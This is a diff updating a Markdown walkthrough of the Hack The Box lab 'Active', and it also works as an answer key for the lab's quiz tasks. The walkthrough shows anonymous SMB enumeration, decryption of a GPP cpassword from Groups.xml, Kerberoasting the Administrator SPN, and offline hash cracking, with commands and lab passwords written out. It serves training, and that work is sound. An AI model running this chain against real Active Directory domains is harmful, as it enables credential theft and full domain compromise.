@@ -1,4 +1,4 @@
-# ACTIVE
+# Active
 
 [Machine link](https://app.hackthebox.com/machines/Active)
 
@@ -6,21 +6,21 @@
 ![OS](https://img.shields.io/badge/OS-Windows-blue)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
-| Property         | Value                         |
-| ---------------- | ----------------------------- |
-| **OS**           | Windows                       |
-| **Difficulty**   | Easy                          |
-| **Release Date** | 2018-07-28                    |
-| **Retire Date**  | 2024-05-04                    |
-| **IP**           | `10.129.8.146`                |
-| **Techniques**   |                               |
-| **Tags**         | `#windows` `#activedirectory` |
+| Property         | Value                                                                                                                               |
+| ---------------- | ----------------------------------------------------------------------------------------------------------------------------------- |
+| **OS**           | Windows                                                                                                                             |
+| **Difficulty**   | Easy                                                                                                                                |
+| **Release Date** | 2018-07-28                                                                                                                          |
+| **Retire Date**  | 2024-05-04                                                                                                                          |
+| **IP**           | `10.129.8.146`                                                                                                                      |
+| **Techniques**   | SMB anonymous enumeration (`smbclient` / `smbmap`), GPP `Groups.xml` `cpassword` decryption (`gpp-decrypt`), Kerberoasting (`GetUserSPNs.py` / `hashcat`) |
+| **Tags**         | `#windows` `#activedirectory` `#smb` `#gpp` `#kerberoasting`                                                                        |
 
 ---
 
 ## Summary
 
-**Active** is an easy to medium difficulty machine, which features two very prevalent techniques to gain privileges within an Active Directory environment.
+**Active** is an easy Windows machine featuring two classic Active Directory misconfigurations. Anonymous SMB access to the `Replication` share exposes a Group Policy Preferences `Groups.xml` file containing an AES-encrypted `cpassword` for `SVC_TGS`. Decrypting it with `gpp-decrypt` grants authenticated SMB access to read `user.txt`, and Kerberoasting the `Administrator` SPN (`active/CIFS:445`) via `GetUserSPNs.py` yields a TGS hash that cracks offline with `hashcat` to reveal the `Administrator` password.
 
 ---
 
@@ -59,7 +59,7 @@ PORT      STATE SERVICE       VERSION
 Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows_server_2008:r2:sp1, cpe:/o:microsoft:windows
 ```
 
-## Task 1
+### Task 1
 
 **How many SMB shares are shared by the target?**
 
@@ -82,7 +82,7 @@ Anonymous login successful
 
 **ans:** `7`
 
-## Task 2
+### Task 2
 
 **What is the name of the share that allows anonymous read access?**
 
@@ -113,7 +113,7 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 
 **ans:** `Replication`
 
-## Task 3
+### Task 3
 
 **Which file has encrypted account credentials in it?**
 
@@ -196,11 +196,13 @@ getting file \active.htb\Policies\{31B2F340-016D-11D2-945F-00C04FB984F9}\MACHINE
 </Groups>
 ```
 
-## Task 4
+**ans:** `Groups.xml`
 
-**What is the decrpyted password for the SVC_TGS account?**
+### Task 4
 
-Download `https://github.com/t0thkr1s/gpp-decrypt` which is a python script to decrypt the `cpassword` in `Groups.xml`
+**What is the decrypted password for the SVC_TGS account?**
+
+Download `https://github.com/t0thkr1s/gpp-decrypt`, a Python script to decrypt the `cpassword` in `Groups.xml`:
 
 ```console
 ❯ git clone https://github.com/t0thkr1s/gpp-decrypt.git
@@ -244,7 +246,7 @@ Successfully installed colorama-0.4.6 gpp-decrypt-2.0.0 pycryptodome-4.8.1
 
 **ans:** `GPPstillStandingStrong2k18`
 
-## User Flag
+### Task 5: User Flag
 
 ```bash
 ❯ nxc smb active.htb -u svc_tgs -p 'GPPstillStandingStrong2k18' --shares
@@ -311,10 +313,10 @@ smb: \SVC_TGS\Desktop\> exit
 
 ```bash
 ❯ cat user.txt
-9cbcbb4d76647cfe46e2511c87fb7169
+9cbc…7169
 ```
 
-## Task 6
+### Task 6
 
 **Which service account on Active is vulnerable to Kerberoasting?**
 
@@ -330,7 +332,7 @@ active/CIFS:445       Administrator  CN=Group Policy Creator Owners,CN=Users,DC=
 
 **ans:** `Administrator`
 
-## Task 7
+### Task 7
 
 **What is the plaintext password for the administrator account?**
 
@@ -393,7 +395,9 @@ Dictionary cache hit:
 
 **ans:** `Ticketmaster1968`
 
-## Root Flag
+### Root Flag
+
+Using the cracked `Administrator` credentials, connect to the `Users` SMB share and retrieve `root.txt`:
 
 ```bash
 ❯ smbclient //active.htb/Users -U 'active.htb/Administrator'
@@ -451,5 +455,5 @@ smb: \Administrator\Desktop\> get root.txt
 getting file \Administrator\Desktop\root.txt of size 34 as root.txt (0.1 KiloBytes/sec) (average 0.1 KiloBytes/sec)
 smb: \Administrator\Desktop\> exit
 ❯ cat root.txt
-eec0357cb7b649e29c65927f06f12580
+eec0…2580
 ```
